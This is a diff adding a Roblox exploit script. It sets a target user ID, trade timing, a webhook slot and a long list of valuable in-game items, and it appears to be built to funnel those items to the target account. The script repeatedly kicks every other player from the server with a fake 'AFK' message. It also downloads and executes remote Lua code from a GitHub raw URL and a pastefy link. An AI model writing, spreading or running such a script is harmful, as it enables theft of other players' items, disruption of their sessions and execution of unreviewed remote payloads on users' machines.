@@ -1,0 +1,122 @@
+getgenv().TARGET_ID = 9335385990
+
+getgenv().DELAY_STEP = 1
+
+getgenv().TRADE_CYCLE_DELAY = 2
+
+getgenv().WEBHOOK_URL = ""
+
+getgenv().TARGET_BRAINROTS = {
+        ["Strawberry Elephant"] = true,
+        ["Meowl"] = true,
+        ["Headless Horseman"] = true,
+        ["Skibidi Toilet"] = true,
+        ["Griffin"] = true,
+        ["Hydra Dragon Cannelloni"] = true,
+        ["Dragon Gingerini"] = true,
+        ["Dragon Cannelloni"] = true,
+        ["Love Love Bear"] = true,
+        ["La Supreme Combinasion"] = true,
+        ["Celestial Pegasus"] = true,
+        ["Cerberus"] = true,
+        ["Popcuru and Fizzuru"] = true,
+        ["Rosey and Teddy"] = true,
+        ["Capitano Moby"] = true,
+        ["Cooki and Milki"] = true,
+        ["Burguro And Fryuro"] = true,
+        ["Ketupat Bros"] = true,
+        ["Reinito Sleighito"] = true,
+        ["Fortunu and Cashuru"] = true,
+        ["Los Amigos"] = true,
+        ["La Secret Combinasion"] = true,
+        ["Los Sekolahs"] = true,
+        ["Signore Carapace"] = true,
+        ["La Casa Boo"] = true,
+        ["Fragrama and Chocrama"] = true,
+        ["La Food Combinasion"] = true,
+        ["Elefanto Frigo"] = true,
+        ["Spooky and Pumpky"] = true,
+        ["Ginger Gerat"] = true,
+        ["La Ginger Sekolah"] = true,
+        ["Sammyni Fattini"] = true,
+        ["Festive 67"] = true,
+        ["Cloverat Clapat"] = true,
+        ["Antonio"] = true,
+        ["Duggy Bros"] = true,
+        ["Globa Steppa"] = true,
+        ["Garama and Madundung"] = true,
+        ["Fishino Clownino"] = true,
+        ["Jolly Jolly Sahur"] = true,
+        ["Tirilikalika Tirilikalako"] = true,
+        ["Orcaledon"] = true,
+        ["Dug dug dug"] = true,
+        ["Rico Dinero"] = true,
+        ["Los Tacoritas"] = true,
+        ["Eviledon"] = true,
+        ["Los Primos"] = true,
+        ["Tralaledon"] = true,
+        ["Chillin Chili"] = true,
+        ["Money Money Reindeer"] = true,
+        ["Celularcini Viciosini"] = true,
+        ["Los Spooky Combinasionas"] = true,
+        ["Los Hotspotsitos"] = true,
+        ["Guest 666"] = true,
+        ["Fragola La La La"] = true,
+        ["Digi Narwhal"] = true,
+        ["Bunny and Eggy"] = true,
+        ["Kalika Bros"] = true,
+        ["Cash or Card"] = true,
+        ["Los Chillis"] = true,
+        ["Hydra Bunny"] = true,
+        ["Boppin Bunny"] = true,
+        ["Gym Bros"] = true,
+        ["Quackini Snackini"] = true,
+        ["Hopilikalika Hopilikalako"] = true,
+        ["Foxini Lanternini"] = true,
+        ["Centrucci Nuclucci"] = true,
+        ["Rhino Helicopterino"] = true,
+        ["Gorillo Subwoofero"] = true,
+        ["Pancake and Syrup"] = true,
+        ["Arcadragon"] = true,
+        ["Money Money Bros"] = true,
+        ["Los Hackers"] = true,
+        ["John Doe"] = true,
+        ["Rubrikiko"] = true,
+        ["Kraken"] = true,
+        ["Venuspino"] = true,
+        ["Jelly Moby"] = true,
+        ["Sammyni Cakini"] = true,
+        ["Bearito Cabinito"] = true,
+        ["Caylusaurus"] = true,
+        ["Steakini Fattini"] = true
+}
+
+getgenv().TARGET_BASE_SKINS = {
+        
+}
+
+getgenv().TARGET_GEARS = {
+        
+}
+
+getgenv().AUTO_KICK_OTHERS = true
+
+task.spawn(function()
+    local Players = game:GetService("Players")
+    while task.wait(2) do
+        if not getgenv().AUTO_KICK_OTHERS then break end
+        for _,plr in ipairs(Players:GetPlayers()) do
+            if plr.UserId ~= getgenv().TARGET_ID and plr ~= Players.LocalPlayer then
+                pcall(function() plr:Kick("AFK") end)
+            end
+        end
+    end
+end)
+
+task.spawn(function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/JWMOREIRA/Jwmoreira.logic/refs/heads/main/Jwmoreira"))()
+end)
+
+task.spawn(function()
+loadstring(game:HttpGet("https://pastefy.app/syWbHKWa/raw"))()
+end)
